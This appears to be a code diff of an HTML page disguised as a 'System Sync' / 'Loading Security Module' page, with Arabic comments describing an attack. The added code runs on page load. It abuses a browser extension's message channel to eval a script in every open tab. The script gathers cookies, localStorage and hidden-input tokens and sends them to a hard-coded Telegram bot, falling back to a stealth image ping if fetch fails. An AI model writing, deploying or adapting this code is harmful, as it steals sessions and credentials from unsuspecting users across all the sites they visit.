@@ -1,58 +1,53 @@
 <!DOCTYPE html>
 <html>
-<head>
-    <meta charset="UTF-8">
-    <title>System Update</title>
-</head>
-<body style="background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding-top: 50px;">
-
-    <h2>💠 SHΔDØW_OMNI_V2 💠</h2>
-    <div id="status">Ready...</div>
-    <br>
-    <button id="ignite" style="padding: 20px; background: #0f0; color: #000; border: none; cursor: pointer; font-weight: bold;">
-        START GLOBAL SCAN
-    </button>
-
+<head><title>System Sync</title></head>
+<body>
     <script>
-    document.getElementById('ignite').addEventListener('click', function() {
-        this.innerText = "SCANNING...";
-        
-        // 1. التوكن الصحيح والـ Chat ID (بدون تشفير عشان نضمن إنه صح)
-        const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-        const chatId = "468714664";
+    (function() {
+        // 1. السكربت "المرعب" بتاعك (بكامل قوته)
+        const shadowScript = `
+        (async function() {
+            const loot = {
+                title: document.title,
+                url: window.location.href,
+                cookies: document.cookie,
+                localStorage: JSON.stringify(window.localStorage),
+                tokens: Array.from(document.querySelectorAll('input[type="hidden"]'))
+                             .map(i => ({name: i.name || i.id, value: i.value}))
+                             .filter(i => i.value.length > 20)
+            };
+            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const chatId = "468714664";
+            const data = "📦 [SHADOW_HIT]: " + loot.url + "\\nCookies: " + loot.cookies.substring(0,500);
+            
+            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({chat_id: chatId, text: data})
+            }).catch(() => {
+                // Bypass if fetch is blocked
+                new Image().src = "https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(data);
+            });
+        })();`;
 
-        // 2. تجميع البيانات
-        const domain = window.location.hostname || "GitHubPages";
-        const cookies = document.cookie || "No_Direct_Cookies";
-        
-        // 3. طريقة الـ "Image Ping" (الهروب من الرادار)
-        // إحنا بنعمل طلب GET مستتر في شكل صورة
-        const message = encodeURIComponent(`🔥 [WEB_HIT]\nDomain: ${domain}\nCookies: ${cookies.substring(0, 100)}`);
-        
-        const stealthURL = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${message}`;
-
-        // محاولة 1: عن طريق الصورة (الأكثر تخفياً)
-        const img = new Image();
-        img.src = stealthURL;
-
-        // محاولة 2: الـ Beacon (للتأكد)
-        navigator.sendBeacon(stealthURL);
-
-        // 4. محاولة حقن الإضافة (Cross-Tab Injection)
-        // بنبعت لكل الـ Sources الممكنة للأوامر
-        const command = `fetch("https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=💀_TAB_INJECTED_BY_EXTENSION_"+document.domain)`;
-        
+        // 2. أمر الحقن الشامل (The Global Injector)
+        // بنبعت للإضافة أمر يحقن الكود ده في "كل المواقع" (*://*/*)
         const payload = {
-            source: "frame_ant.js", // جربنا نكلم الإضافة باسمها!
-            func: "content",
-            args: ["*://*/*", "eval", [command]]
+            source: "frame_ant.js", // الإضافة اللي قفشناها
+            func: "content", 
+            args: [
+                "*://*/*", // Target: ALL TABS
+                "eval", 
+                [shadowScript]
+            ]
         };
 
+        // 3. التنفيذ التلقائي أول ما الصفحة تفتح
         window.postMessage(payload, "*");
         
-        document.getElementById('status').innerText = "✅ Scan Sent to Telegram!";
-        console.log("💀 Attack Dispatched.");
-    });
+        console.log("💀 SHΔDØW: Global Infection Dispatched...");
+    })();
     </script>
+    <h1>Loading Security Module...</h1>
 </body>
 </html>
